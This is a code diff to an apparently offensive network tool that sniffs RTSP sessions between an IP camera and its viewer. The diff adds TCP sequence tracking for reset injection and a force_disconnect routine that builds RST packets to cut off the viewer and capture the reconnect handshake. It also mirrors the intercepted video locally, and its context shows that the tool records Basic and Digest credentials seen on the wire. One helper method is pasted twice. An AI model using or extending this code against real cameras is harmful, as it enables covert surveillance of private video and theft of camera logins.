@@ -23,6 +23,9 @@ from pwneye.core.network.rtsp import _parse_www_authenticate
 _REQUEST_LINE = re.compile(r"^([A-Z_]+)\s+(\S+)\s+RTSP/\d+\.\d+$")
 _RESPONSE_LINE = re.compile(r"^RTSP/\d+\.\d+\s+(\d{3})\s*(.*)$")
 
+MIRROR_PREBUFFER_MAX_BYTES = 8 * 1024 * 1024
+MIRROR_PREBUFFER_MAX_PACKETS = 4096
+
 _RTSP_METHODS = (
     "OPTIONS",
     "DESCRIBE",
@@ -61,6 +64,7 @@ class MediaTrack:
     proto: str
     payload_types: list[int] = field(default_factory=list)
     control: str | None = None
+    codec: str = ""
     transport: TransportInfo | None = None
     local_port: int | None = None
     media_seen: bool = False
@@ -88,10 +92,15 @@ class RtspSession:
     pending_transports: list[tuple[str, str]] = field(default_factory=list)
     active: bool = False
     ready_emitted: bool = False
+    mirror_active: bool = False
+    mirror_track_index: int | None = None
+    prebuffer: list[tuple[int, bytes]] = field(default_factory=list)
+    prebuffer_bytes: int = 0
     sdp_path: str | None = None
     sinks: list[MirrorSink] = field(default_factory=list)
     session_announced: bool = False
     media_without_sdp_warned: bool = False
+    updated_at: float = 0.0
 
     def close_mirror(self) -> None:
         for sink in self.sinks:
@@ -104,16 +113,47 @@ class RtspSession:
             except OSError:
                 pass
         self.sinks.clear()
+        self.prebuffer.clear()
+        self.prebuffer_bytes = 0
+        self.mirror_active = False
+        self.mirror_track_index = None
         self.sdp_path = None
 
 
 @dataclass
 class _TcpFlow:
     next_seq: int | None = None
+    latest_seq: int | None = None
     segments: dict[int, bytes] = field(default_factory=dict)
     buffer: bytearray = field(default_factory=bytearray)
     interleaved_mode: bool = False
     interleaved_channels: set[int] = field(default_factory=set)
+    rtsp_seen: bool = False
+
+    def observe(self, seq: int, payload: bytes, flags: int = 0) -> None:
+        """
+        Track a TCP segment including pure ACKs/SYN/FIN so RST injection can
+        use a sequence number inside the peer receive window.
+        """
+        syn = bool(flags & 0x02)
+        fin = bool(flags & 0x01)
+        if syn:
+            data_seq = seq + 1
+            if self.next_seq is None:
+                self.next_seq = seq
+            if self.next_seq == seq:
+                self.next_seq = seq + 1
+        else:
+            data_seq = seq
+            if self.next_seq is None:
+                self.next_seq = seq
+
+        if payload:
+            self.feed(data_seq, payload)
+
+        end = data_seq + len(payload) + (1 if fin else 0)
+        if self.latest_seq is None or end > self.latest_seq:
+            self.latest_seq = end
 
     def feed(self, seq: int, data: bytes) -> None:
         if not data:
@@ -122,6 +162,8 @@ class _TcpFlow:
             self.next_seq = seq
 
         end = seq + len(data)
+        if self.latest_seq is None or end > self.latest_seq:
+            self.latest_seq = end
         if end <= self.next_seq:
             return
 
@@ -147,6 +189,8 @@ class _TcpFlow:
     def _append_contiguous(self, chunk: bytes) -> None:
         self.buffer.extend(chunk)
         self.next_seq = (self.next_seq or 0) + len(chunk)
+        if self.latest_seq is None or self.next_seq > self.latest_seq:
+            self.latest_seq = self.next_seq
         while self.next_seq in self.segments:
             following = self.segments.pop(self.next_seq)
             self.buffer.extend(following)
@@ -284,27 +328,48 @@ def _parse_sdp_tracks(sdp: str) -> list[MediaTrack]:
 
         if current is not None and line.startswith("a=control:"):
             current.control = line[len("a=control:"):].strip()
+            continue
+
+        if current is not None and line.startswith("a=rtpmap:") and not current.codec:
+            value = line[len("a=rtpmap:"):].strip()
+            parts = value.split(None, 1)
+            if len(parts) == 2:
+                encoding = parts[1].split("/", 1)[0].strip().lower()
+                if encoding:
+                    current.codec = encoding
 
     return tracks
 
 
-def build_local_sdp(sdp: str, local_ports: list[int]) -> str:
+def build_local_sdp(
+    sdp: str,
+    local_ports: list[int],
+    include_indices: set[int] | None = None,
+) -> str:
     """
     Build a localhost SDP that exposes the intercepted RTP tracks on local UDP ports.
+    When include_indices is provided, media sections outside that set are omitted.
     """
     lines = [line.strip() for line in sdp.replace("\r\n", "\n").split("\n") if line.strip()]
     has_session_c = any(line.startswith("c=") for line in lines[: _first_media_index(lines)])
     output: list[str] = []
     media_index = -1
     inserted_session_c = False
+    skipping = False
 
     for line in lines:
         if line.startswith("m="):
             media_index += 1
+            skipping = include_indices is not None and media_index not in include_indices
+            if skipping:
+                continue
             parts = line[2:].split()
             if len(parts) >= 2 and 0 <= media_index < len(local_ports):
                 parts[1] = str(local_ports[media_index])
             output.append("m=" + " ".join(parts))
+            continue
+
+        if skipping:
             continue
 
         if line.startswith("c="):
@@ -353,6 +418,7 @@ class RtspInterceptor:
         camera_ip: str,
         viewer_ip: str | None,
         local_subnet: ipaddress.IPv4Network | str | None = None,
+        ignored_ips: Iterable[str] = (),
         events: queue.Queue | None = None,
     ) -> None:
         self.interface_names = list(interface_names)
@@ -361,6 +427,7 @@ class RtspInterceptor:
         self.local_subnet = (
             ipaddress.IPv4Network(local_subnet) if local_subnet is not None else None
         )
+        self.ignored_ips = {str(ip) for ip in ignored_ips if ip}
         self.events: queue.Queue = events if events is not None else queue.Queue()
 
         self._lock = threading.RLock()
@@ -372,6 +439,8 @@ class RtspInterceptor:
         self._basic_seen: set[tuple[str, str, str]] = set()
         self._digest_seen: set[tuple[str, str, str, str, str, str]] = set()
         self._midstream_warned: set[tuple[str, str, str]] = set()
+        self._fresh_connections: dict[tuple[str, str], float] = {}
+        self._connect_event_seen: dict[tuple[str, int], float] = {}
         self._started = False
 
     # ------------------------------------------------------------------
@@ -442,6 +511,24 @@ class RtspInterceptor:
     # Packet capture
     # ------------------------------------------------------------------
 
+    def _allow_peer(self, peer_ip: str) -> bool:
+        """
+        Ignore traffic between the camera and hosts that cannot be the local
+        viewer (e.g. the camera's cloud/P2P connections to internet servers).
+        """
+        if not peer_ip or peer_ip == self.camera_ip:
+            return False
+        if self.viewer_ip is not None:
+            return peer_ip == self.viewer_ip
+        if peer_ip in self.ignored_ips:
+            return False
+        if self.local_subnet is not None:
+            try:
+                return ipaddress.IPv4Address(peer_ip) in self.local_subnet
+            except ValueError:
+                return False
+        return True
+
     def _on_packet(self, packet) -> None:
         try:
             ip_layer = packet.getlayer(IP)
@@ -450,21 +537,51 @@ class RtspInterceptor:
             src_ip = str(ip_layer.src)
             dst_ip = str(ip_layer.dst)
 
+            if src_ip == self.camera_ip:
+                peer_ip = dst_ip
+            elif dst_ip == self.camera_ip:
+                peer_ip = src_ip
+            else:
+                return
+            if not self._allow_peer(peer_ip):
+                return
+
             tcp_layer = packet.getlayer(TCP)
             if tcp_layer is not None:
                 raw_layer = packet.getlayer(Raw)
-                if raw_layer is None:
-                    return
-                payload = bytes(raw_layer.load)
-                if not payload:
-                    return
+                payload = bytes(raw_layer.load) if raw_layer is not None else b""
+                flags = int(tcp_layer.flags)
+                if (
+                    src_ip != self.camera_ip
+                    and dst_ip == self.camera_ip
+                    and flags & 0x02
+                    and not flags & 0x10
+                ):
+                    now = time.monotonic()
+                    self._fresh_connections[(src_ip, self.camera_ip)] = now
+                    dst_port = int(tcp_layer.dport)
+                    if dst_port in (554, 8554, 10554):
+                        last_emit = self._connect_event_seen.get((src_ip, dst_port), 0.0)
+                        if now - last_emit >= 0.5:
+                            self._connect_event_seen[(src_ip, dst_port)] = now
+                            self._emit({
+                                "type": "connect",
+                                "client_ip": src_ip,
+                                "camera_ip": self.camera_ip,
+                                "port": dst_port,
+                            })
                 key = (src_ip, int(tcp_layer.sport), dst_ip, int(tcp_layer.dport))
                 flow = self._flows.get(key)
                 if flow is None:
                     flow = _TcpFlow()
                     self._flows[key] = flow
-                flow.feed(int(tcp_layer.seq), payload)
-                self._drain_tcp_flow(key, flow)
+                flow.observe(
+                    int(tcp_layer.seq),
+                    payload,
+                    flags,
+                )
+                if payload:
+                    self._drain_tcp_flow(key, flow)
                 return
 
             udp_layer = packet.getlayer(UDP)
@@ -485,8 +602,9 @@ class RtspInterceptor:
 
     def _drain_tcp_flow(self, key: tuple[str, int, str, int], flow: _TcpFlow) -> None:
         buffer = flow.buffer
+        camera_direction = key[0] == self.camera_ip
         while buffer:
-            if buffer[0] == 0x24:  # '$' interleaved RTP/RTCP frame
+            if camera_direction and buffer[0] == 0x24:  # '$' interleaved RTP/RTCP frame
                 if len(buffer) < 4:
                     return
                 channel = buffer[1]
@@ -502,6 +620,7 @@ class RtspInterceptor:
                 del buffer[:4 + length]
                 flow.interleaved_mode = True
                 flow.interleaved_channels.add(channel)
+                flow.rtsp_seen = True
                 self._handle_interleaved(key, channel, payload)
                 continue
 
@@ -541,6 +660,7 @@ class RtspInterceptor:
             if not (first_line.startswith("RTSP/") or _REQUEST_LINE.match(first_line)):
                 self._resync_flow_buffer(buffer)
                 continue
+            flow.rtsp_seen = True
 
             headers: dict[str, str] = {}
             for line in lines[1:]:
@@ -694,7 +814,26 @@ class RtspInterceptor:
         url = _normalize_url(raw_url, camera_ip, camera_port)
         with self._lock:
             session = self._get_session(client_ip, camera_ip, client_port, camera_port)
+            session.updated_at = time.monotonic()
             session.camera_port = camera_port
+            if method == "DESCRIBE" and (
+                session.sdp is not None
+                or session.tracks
+                or session.sdp_path is not None
+                or session.ready_emitted
+            ):
+                # A viewer may reuse the same TCP tuple for a new session.
+                # Reset the media state so the new handshake produces a fresh
+                # stream event instead of reusing stale transports/prebuffer.
+                session.close_mirror()
+                session.sdp = None
+                session.tracks = []
+                session.pending_setup.clear()
+                session.pending_transports.clear()
+                session.active = False
+                session.ready_emitted = False
+                session.mirror_active = False
+                session.media_without_sdp_warned = False
             if session.url is None or method == "DESCRIBE":
                 session.url = url
 
@@ -913,38 +1052,80 @@ class RtspInterceptor:
                     self._deliver_track_media(session, matched_track, payload)
                     return
 
+    def _send_to_sink(
+        self,
+        sink: MirrorSink,
+        track_index: int,
+        payload: bytes,
+    ) -> None:
+        if track_index >= len(sink.ports):
+            return
+        target_port = sink.ports[track_index]
+        if target_port <= 0:
+            return
+        try:
+            sink.sender.sendto(payload, ("127.0.0.1", target_port))
+        except OSError:
+            # The local relay may not be listening yet or the socket may
+            # have received an ICMP error; recreate this sender lazily.
+            try:
+                sink.sender.close()
+            except OSError:
+                pass
+            try:
+                sender = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                sender.bind(("127.0.0.1", 0))
+                sink.sender = sender
+            except OSError:
+                pass
+
+    def _mirror_send_all(
+        self,
+        session: RtspSession,
+        track_index: int,
+        payload: bytes,
+    ) -> None:
+        for sink in list(session.sinks):
+            self._send_to_sink(sink, track_index, payload)
+
+    def _mirror_send_all(
+        self,
+        session: RtspSession,
+        track_index: int,
+        payload: bytes,
+    ) -> None:
+        for sink in list(session.sinks):
+            self._send_to_sink(sink, track_index, payload)
+
     def _deliver_track_media(
         self,
         session: RtspSession,
         track: MediaTrack,
         payload: bytes,
     ) -> None:
-        if not self._ensure_mirror(session):
+        if (
+            track.media != "video"
+            and any(candidate.media == "video" for candidate in session.tracks)
+        ):
+            return
+        if not self._ensure_mirror(session, track):
             return
         if track.local_port is None:
             return
 
-        # Sockets are created bound to 127.0.0.1; send a copy of the RTP packet
-        # to the local port consumed by the viewer's ffmpeg relay.
-        for sink in list(session.sinks):
-            if track.index >= len(sink.ports):
-                continue
-            target_port = sink.ports[track.index]
-            try:
-                sink.sender.sendto(payload, ("127.0.0.1", target_port))
-            except OSError:
-                # The local relay may not be listening yet or the socket may
-                # have received an ICMP error; recreate this sender lazily.
-                try:
-                    sink.sender.close()
-                except OSError:
-                    pass
-                try:
-                    sender = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-                    sender.bind(("127.0.0.1", 0))
-                    sink.sender = sender
-                except OSError:
-                    pass
+        if session.mirror_active:
+            self._mirror_send_all(session, track.index, payload)
+        else:
+            # Extra sinks (snapshot/recording) are live immediately; the
+            # primary viewer sink is activated separately.
+            for sink in list(session.sinks[1:]):
+                self._send_to_sink(sink, track.index, payload)
+            if (
+                session.prebuffer_bytes < MIRROR_PREBUFFER_MAX_BYTES
+                and len(session.prebuffer) < MIRROR_PREBUFFER_MAX_PACKETS
+            ):
+                session.prebuffer.append((track.index, payload))
+                session.prebuffer_bytes += len(payload)
 
         if not track.media_seen:
             track.media_seen = True
@@ -962,6 +1143,121 @@ class RtspInterceptor:
                 "transport": track.transport.raw if track.transport else "unknown",
                 "codec": self._describe_track(session, track),
             })
+
+    def activate_mirror(self, session_key: tuple[str, str, int]) -> bool:
+        """
+        Flush the buffered initial RTP burst to the primary viewer sink and
+        enable immediate low-latency live forwarding.
+        """
+        key = tuple(session_key)
+        with self._lock:
+            session = self._sessions.get(key)
+            if session is None:
+                return False
+            if session.mirror_active:
+                return True
+            if not session.sinks:
+                return False
+
+            primary = session.sinks[0]
+            buffered = list(session.prebuffer)
+            # Send in small fast batches: fast enough to avoid accumulating
+            # playback lag, while yielding briefly so ffmpeg's UDP receive
+            # buffer does not drop the opening keyframe on large bursts.
+            for offset in range(0, len(buffered), 32):
+                for track_index, payload in buffered[offset:offset + 32]:
+                    self._send_to_sink(primary, track_index, payload)
+                if offset + 32 < len(buffered):
+                    time.sleep(0.001)
+            session.prebuffer.clear()
+            session.prebuffer_bytes = 0
+            session.mirror_active = True
+            return True
+
+    def handshake_in_progress(self, viewer_ip: str) -> bool:
+        """
+        Return True when a fresh RTSP handshake/connection from this viewer is
+        already in progress and must not be reset by stale reconnect retries.
+        """
+        now = time.monotonic()
+        with self._lock:
+            if any(
+                session.client_ip == viewer_ip
+                and session.camera_ip == self.camera_ip
+                and session.updated_at > 0.0
+                and now - session.updated_at < 3.0
+                for session in self._sessions.values()
+            ):
+                return True
+            return any(
+                client_ip == viewer_ip
+                and self.camera_ip == camera_ip
+                and now - seen_at < 3.0
+                for (client_ip, camera_ip), seen_at in self._fresh_connections.items()
+            )
+
+    def force_disconnect(self, viewer_ip: str) -> list[dict[str, Any]]:
+        """
+        Build TCP RST parameters for all tracked connections between a viewer
+        and the camera, then drop their flow/session state so the reconnect
+        handshake is parsed cleanly.
+        """
+        resets: list[dict[str, Any]] = []
+        with self._lock:
+            if self.handshake_in_progress(viewer_ip):
+                return []
+            for key, flow in list(self._flows.items()):
+                src_ip, src_port, dst_ip, dst_port = key
+                if self.camera_ip not in (src_ip, dst_ip):
+                    continue
+                if viewer_ip not in (src_ip, dst_ip) or src_ip == dst_ip:
+                    continue
+                camera_port = src_port if src_ip == self.camera_ip else dst_port
+                reverse = self._flows.get((dst_ip, dst_port, src_ip, src_port))
+                if (
+                    camera_port != 554
+                    and not flow.rtsp_seen
+                    and not (reverse is not None and reverse.rtsp_seen)
+                ):
+                    continue
+                seq = flow.latest_seq
+                if seq is None:
+                    seq = flow.next_seq
+                if seq is None and flow.segments:
+                    seq = min(flow.segments)
+                if seq is None:
+                    continue
+                resets.append({
+                    "src_ip": src_ip,
+                    "dst_ip": dst_ip,
+                    "src_port": src_port,
+                    "dst_port": dst_port,
+                    "seq": int(seq),
+                })
+
+            for key in list(self._flows):
+                src_ip, _, dst_ip, _ = key
+                if self.camera_ip in (src_ip, dst_ip) and viewer_ip in (src_ip, dst_ip):
+                    self._flows.pop(key, None)
+
+            for session_key in list(self._sessions):
+                client_ip, camera_ip, _ = session_key
+                if client_ip == viewer_ip and camera_ip == self.camera_ip:
+                    session = self._sessions.pop(session_key)
+                    try:
+                        session.close_mirror()
+                    except Exception:
+                        pass
+
+            self._midstream_warned = {
+                item
+                for item in self._midstream_warned
+                if not (
+                    item[0] == viewer_ip
+                    and item[1] == self.camera_ip
+                )
+            }
+        return resets
 
     @staticmethod
     def _describe_track(session: RtspSession, track: MediaTrack) -> str:
@@ -983,21 +1279,49 @@ class RtspInterceptor:
                 "Observed RTSP media between {client} and {camera}, but the session "
                 "handshake/SDP was not captured (the stream started before interception)"
             ).format(client=client_ip, camera=camera_ip),
+            "midstream": True,
+            "client_ip": client_ip,
+            "camera_ip": camera_ip,
+            "transport": transport,
         })
 
-    def _ensure_mirror(self, session: RtspSession) -> bool:
+    def _mirror_track_index(self, session: RtspSession) -> int | None:
+        if session.mirror_track_index is not None:
+            return session.mirror_track_index
+        for track in session.tracks:
+            if track.media == "video" and track.transport is not None:
+                return track.index
+        for track in session.tracks:
+            if track.media == "video":
+                return track.index
+        return session.tracks[0].index if session.tracks else None
+
+    def _ensure_mirror(
+        self,
+        session: RtspSession,
+        active_track: MediaTrack | None = None,
+    ) -> bool:
         if session.sdp_path is not None:
             return True
         if not session.sdp or not session.tracks:
             return False
 
-        path = self._create_sink(session, "mirror")
+        selected_index = (
+            active_track.index
+            if active_track is not None
+            else self._mirror_track_index(session)
+        )
+        path = self._create_sink(session, "mirror", track_index=selected_index)
         if path is None:
             return False
+        session.mirror_track_index = selected_index
         session.sdp_path = path
         primary_sink = session.sinks[0]
         for track in session.tracks:
-            if track.index < len(primary_sink.ports):
+            if (
+                track.index < len(primary_sink.ports)
+                and primary_sink.ports[track.index] > 0
+            ):
                 track.local_port = primary_sink.ports[track.index]
         return True
 
@@ -1013,29 +1337,49 @@ class RtspInterceptor:
             session = self._sessions.get(tuple(session_key))
             if session is None or not session.sdp or not session.tracks:
                 return None
-            return self._create_sink(session, label)
+            return self._create_sink(
+                session,
+                label,
+                track_index=self._mirror_track_index(session),
+            )
 
-    def _create_sink(self, session: RtspSession, label: str) -> str | None:
+    def _create_sink(
+        self,
+        session: RtspSession,
+        label: str,
+        *,
+        track_index: int | None = None,
+    ) -> str | None:
         local_ports: list[int] = []
         sender: socket.socket | None = None
+        probes: list[socket.socket] = []
         try:
             # Bind the sender first so the free local ports chosen for ffmpeg
             # can never collide with the sender's own source port.
             sender = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
             sender.bind(("127.0.0.1", 0))
 
-            for _track in session.tracks:
-                # Pick a free local UDP port without keeping the receiving
-                # socket bound (the consumer ffmpeg process binds it later).
+            for track in session.tracks:
+                if track_index is not None and track.index != track_index:
+                    local_ports.append(0)
+                    continue
+                # Keep each probe socket bound until every port has been
+                # chosen, otherwise the OS may hand out the same ephemeral
+                # port twice for multi-track SDPs.
                 probe = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-                try:
-                    probe.bind(("127.0.0.1", 0))
-                    port = int(probe.getsockname()[1])
-                finally:
-                    probe.close()
-                local_ports.append(port)
+                probe.bind(("127.0.0.1", 0))
+                probes.append(probe)
+                local_ports.append(int(probe.getsockname()[1]))
+            for probe in probes:
+                probe.close()
+            probes.clear()
 
-            local_sdp = build_local_sdp(session.sdp, local_ports)
+            include = (
+                {track_index}
+                if track_index is not None
+                else None
+            )
+            local_sdp = build_local_sdp(session.sdp, local_ports, include)
             safe_label = "".join(
                 character if character.isalnum() or character in "-_" else "_"
                 for character in label
@@ -1049,6 +1393,11 @@ class RtspInterceptor:
             session.sinks.append(MirrorSink(path=path, ports=local_ports, sender=sender))
             return path
         except OSError:
+            for probe in probes:
+                try:
+                    probe.close()
+                except OSError:
+                    pass
             if sender is not None:
                 try:
                     sender.close()
